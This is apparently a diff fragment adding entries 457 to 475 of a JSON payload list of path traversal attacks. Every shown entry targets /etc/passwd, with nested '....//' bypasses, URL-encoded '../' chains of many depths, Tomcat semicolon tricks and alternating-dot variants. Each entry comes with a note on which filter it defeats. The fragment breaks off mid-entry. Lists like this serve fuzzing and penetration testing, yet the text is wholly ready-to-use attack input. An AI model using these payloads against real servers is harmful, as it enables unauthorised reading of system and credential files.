+{"id":457,"category":"Path Traversal","subcategory":"Nested bypass","payload":"....//....//....//etc/passwd","description":"Defeats a single non-recursive '../' strip."},
+{"id":458,"category":"Path Traversal","subcategory":"URL-encoded","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Percent-encoded '../../../etc/passwd'."},
+{"id":459,"category":"Path Traversal","subcategory":"Semicolon path","payload":"..;/..;/..;/etc/passwd","description":"Tomcat/Java path-parameter traversal trick."},
+{"id":460,"category":"Path Traversal","subcategory":"Encoded (4 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Four-level URL-encoded traversal."},
+{"id":461,"category":"Path Traversal","subcategory":"Encoded (5 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Five-level URL-encoded traversal."},
+{"id":462,"category":"Path Traversal","subcategory":"Encoded (6 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Six-level URL-encoded traversal."},
+{"id":463,"category":"Path Traversal","subcategory":"Encoded (7 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Seven-level URL-encoded traversal."},
+{"id":464,"category":"Path Traversal","subcategory":"Encoded (8 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Eight-level URL-encoded traversal."},
+{"id":465,"category":"Path Traversal","subcategory":"Encoded (9 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Nine-level URL-encoded traversal."},
+{"id":466,"category":"Path Traversal","subcategory":"Encoded (10 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Ten-level URL-encoded traversal."},
+{"id":467,"category":"Path Traversal","subcategory":"Encoded (11 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Eleven-level URL-encoded traversal."},
+{"id":468,"category":"Path Traversal","subcategory":"Encoded (12 levels)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd","description":"Twelve-level URL-encoded traversal."},
+{"id":469,"category":"Path Traversal","subcategory":"Nested // x3","payload":"....//....//....//etc/passwd","description":"Triple nested-slash bypass."},
+{"id":470,"category":"Path Traversal","subcategory":"Nested // x4","payload":"....//....//....//....//etc/passwd","description":"Quadruple nested-slash bypass."},
+{"id":471,"category":"Path Traversal","subcategory":"Nested // x5","payload":"....//....//....//....//....//etc/passwd","description":"Five-level nested-slash bypass."},
+{"id":472,"category":"Path Traversal","subcategory":"Nested // x6","payload":"....//....//....//....//....//....//etc/passwd","description":"Six-level nested-slash bypass."},
+{"id":473,"category":"Path Traversal","subcategory":"Nested // x7","payload":"....//....//....//....//....//....//....//etc/passwd","description":"Seven-level nested-slash bypass."},
+{"id":474,"category":"Path Traversal","subcategory":"Alternating ./ x3","payload":"..././..././..././etc/passwd","description":"Alternating dots/slashes to bypass naive filters."},
+{"id":475,"category":"Path Traversal","subcategory":"Alternating
